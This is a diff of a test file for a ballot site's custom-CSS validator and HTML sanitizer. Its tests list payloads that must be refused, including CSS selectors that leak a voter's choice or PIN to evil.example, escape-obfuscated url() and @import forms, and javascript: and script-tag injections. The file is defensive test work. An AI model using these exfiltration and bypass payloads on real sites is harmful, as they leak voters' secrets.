@@ -11,13 +11,14 @@ import { after, before, describe, test } from 'node:test';
 
 import { SUPPORTED_LOCALES } from '../public/i18n.js';
 import { safeUrl } from '../public/theme-policy.js';
-import { createApp, withCustomCss } from '../src/server.mjs';
+import { createApp, withCustomCss, withThemeColors } from '../src/server.mjs';
 import {
   LANDING_LANGS,
   SECTION_TYPES,
   defaultSections,
   exportTheme,
   loadForkDefaults,
+  repairTheme,
   themeFromFile,
   themeWarnings,
   validateLanding,
@@ -216,16 +217,64 @@ describe('rich text (Markdown subset)', () => {
 });
 
 describe('custom CSS validator', () => {
-  test('accepts ordinary CSS and same-origin / https url()', () => {
+  test('accepts ordinary CSS and embedded images and fonts', () => {
     for (const css of [
-      'body { color: #111 }',
-      '.hero { background: url("/images/a.png") }',
-      ".hero { background: url('https://cdn.example.org/a.png') }",
+      'body { color: #111; scroll-behavior: smooth; overscroll-behavior: contain }',
+      '.hero { background: url("data:image/png;base64,iVBORw0KGgo=") }',
+      ".hero { background: url( 'data:image/svg+xml,%3Csvg xmlns=%22http://www.w3.org/2000/svg%22/%3E' ) no-repeat }",
       '@media (max-width: 40rem) { .x { display: block } }',
-      '@font-face { font-family: X; src: url(/fonts/x.woff2) format("woff2") }',
+      '@font-face { font-family: X; src: url(data:font/woff2;base64,d09GMgAB) format("woff2") }',
+      '.mask { mask: url(#cut); content: "see https://example.org/ and /* this */" }',
     ]) {
       assert.equal(validateCustomCss(css), css.trim());
     }
+  });
+
+  test('refuses every address: on a ballot page the request itself would tell a choice or a PIN', () => {
+    const leaks = [
+      '.choice:has(input[value="yes"]:checked) { background: url(https://evil.example/?yes) }',
+      '.pin-key[data-digit="7"]:active { background: url(/x?7) }',
+      '@font-face { font-family: x; src: url(https://evil.example/7.woff2); unicode-range: U+37 }',
+      ':root { --x: url(//evil.example/a) }',
+      // Read as a browser reads it: none of these hides the address.
+      'a { content: "/*" } b { background: url(https://evil.example/) } c { content: "*/" }',
+      'a { content: "\r; } b { background: url(https://evil.example/) } c { content: " }',
+      'a { background: \\75 rl(https://evil.example/) }',
+      'a { background: u\\72\nl("https://evil.example/") }',
+      'a { background: URL(\t"https://evil.example/" ) }',
+      'a { background: url(https://evil.example/',
+      'a { background: image-set("https://evil.example/" 1x) }',
+      'a { background: -webkit-image-set(url(https://evil.example/) 1x) }',
+      'a { background: cross-fade(url(data:image/png,), "https://evil.example/", 50%) }',
+      '@font-face { font-family: x; src: src("https://evil.example/") }',
+      'a { mask: url("data:image/svg+xml,<svg><image href=\'https://evil.example/\'/></svg>#m") }',
+      'a { mask: url("data:image/svg+xml;base64,PHN2Zz48aW1hZ2UgaHJlZj0iaHR0cHM6Ly9ldmlsLmV4YW1wbGUvIi8+PC9zdmc+#m") }',
+      '@im\\70ort "data:text/css,a{}";',
+      '/* a */@import/**/"https://evil.example/x.css";',
+    ];
+    for (const css of leaks) assert.throws(() => validateCustomCss(css), (err) => err.status === 400 && err.extra.field === 'css', css);
+  });
+
+  test('a lazy image in custom HTML would load when CSS shows it, so images always load with the page', () => {
+    assert.equal(
+      sanitizeCustomHtml('<img id="custom-yes" loading="lazy" src="https://cdn.example.org/a.png" alt="">'),
+      '<img id="custom-yes" src="https://cdn.example.org/a.png" alt="" />',
+    );
+  });
+
+  test('a stored theme keeps every part this version can use', () => {
+    const { theme, problems } = repairTheme({
+      landing: { sections: [{ id: 'a', type: 'hero', props: { heading: 'Kept' } }, { id: 'b', type: 'from_a_newer_version' }, { id: 'a', type: 'divider' }] },
+      css: 'body { color: red } .hero { background: center / cover url(https://cdn.example.org/a.png) } a { color: blue }',
+      headerHtml: '<p>Kept</p>',
+    });
+    assert.deepEqual(theme.landing.sections.map((s) => s.props.heading), ['Kept']);
+    assert.equal(theme.css, 'body { color: red } .hero { background: center / cover url(data:,) } a { color: blue }');
+    assert.equal(theme.headerHtml, '<p>Kept</p>');
+    assert.equal(problems.length, 3);
+    assert.match(problems.join('\n'), /unknown type from_a_newer_version[\s\S]*share the id a[\s\S]*cdn\.example\.org/);
+    assert.deepEqual(validateTheme(theme), theme, 'what is left is valid');
+    assert.deepEqual(repairTheme('garbage').theme, validateTheme({}));
   });
 
   test('refuses script vectors, imports and foreign url()', () => {
@@ -244,7 +293,7 @@ describe('custom CSS validator', () => {
       'a { background: url(\\6a avascript:alert(1)) }',
       'a { background: url(java/**/script:alert(1)) }',
       'a { b: image-set("http://x.example/a.png" 1x) }',
-      `a { b: c }${'x'.repeat(200 * 1024)}`,
+      `a { b: c }${'x'.repeat(512 * 1024)}`,
     ]) {
       assert.throws(() => validateCustomCss(css), (err) => err.status === 400 && err.extra.field === 'css', css.slice(0, 60));
     }
@@ -330,11 +379,11 @@ describe('custom HTML sanitizer (XSS corpus)', () => {
 });
 
 describe('fork-level files', () => {
-  test('valid files become the fork default; invalid ones log and fall back', async () => {
+  test('valid files become the fork default; an invalid part logs and is left out', async () => {
     const dir = await mkdtemp(path.join(os.tmpdir(), 'zkv-fork-'));
     try {
       await writeFile(path.join(dir, 'landing.json'), JSON.stringify({ sections: [{ id: 'hello', type: 'hero', props: { heading: 'Fork hello' } }] }));
-      await writeFile(path.join(dir, 'custom.css'), '@import url(/x.css);');
+      await writeFile(path.join(dir, 'custom.css'), '@import url(/x.css); a { color: red }');
       await writeFile(path.join(dir, 'header.html'), '<p>Hi<script>alert(1)</script></p>');
       const logs = [];
       const fork = loadForkDefaults(
@@ -348,8 +397,8 @@ describe('fork-level files', () => {
       );
       assert.equal(fork.sources.landing, 'file');
       assert.equal(fork.theme.landing.sections[0].props.heading, 'Fork hello');
-      assert.equal(fork.sources.css, 'builtin');
-      assert.equal(fork.theme.css, '');
+      assert.equal(fork.sources.css, 'file');
+      assert.equal(fork.theme.css, '@removed url(data:,); a { color: red }');
       assert.equal(fork.sources.headerHtml, 'file');
       assert.equal(fork.theme.headerHtml, '<p>Hi</p>');
       assert.equal(fork.sources.footerHtml, 'builtin');
@@ -396,6 +445,13 @@ describe('custom CSS link placement', () => {
   test('linked after the last stylesheet on public pages', () => {
     const out = withCustomCss(html, { pathname: '/', file: 'index.html', safeMode: false, landingService: svc });
     assert.match(out, /voter-theme\.css" \/>\n\s+<link rel="stylesheet" href="\/site\/custom-0123456789abcdef\.css" data-custom-css \/>/);
+  });
+  test('Appearance colours come before it, so the custom CSS has the last word; neither in safe mode', () => {
+    const layout = { theme: { light: { card: '#ffffff' }, dark: {} } };
+    const page = (safeMode) => withCustomCss(withThemeColors(html, { safeMode, layout }), { pathname: '/', file: 'index.html', safeMode, landingService: svc });
+    assert.match(page(false), /voter-theme\.css"[\s\S]*\/api\/layout\/theme-[0-9a-f]{16}\.css" data-layout-theme \/>\s+<link [^>]*data-custom-css/);
+    assert.equal(page(true), html);
+    assert.equal(withThemeColors(html, { safeMode: false, layout: { theme: { light: {}, dark: {} } } }), html);
   });
   test('never on admin pages, setup, or in safe mode', () => {
     for (const [pathname, file] of [['/site-admin', 'site-admin.html'], ['/admin', 'admin.html'], ['/back-office', 'back-office.html'], ['/office', 'index.html'], ['/office/pages', 'index.html'], ['/setup', 'index.html'], ['/explorer', 'admin.html']]) {
@@ -645,7 +701,7 @@ describe('fork files at boot', () => {
   before(() =>
     h.start(async (tmp) => {
       await writeFile(path.join(tmp, 'landing.json'), JSON.stringify({ sections: [{ id: 'fork', type: 'hero', props: { heading: 'Fork default' } }] }));
-      await writeFile(path.join(tmp, 'custom.css'), 'body { background: url(javascript:alert(1)) }');
+      await writeFile(path.join(tmp, 'custom.css'), '</style>');
       await writeFile(path.join(tmp, 'footer.html'), '<p>Fork footer</p>');
       return {};
     }),
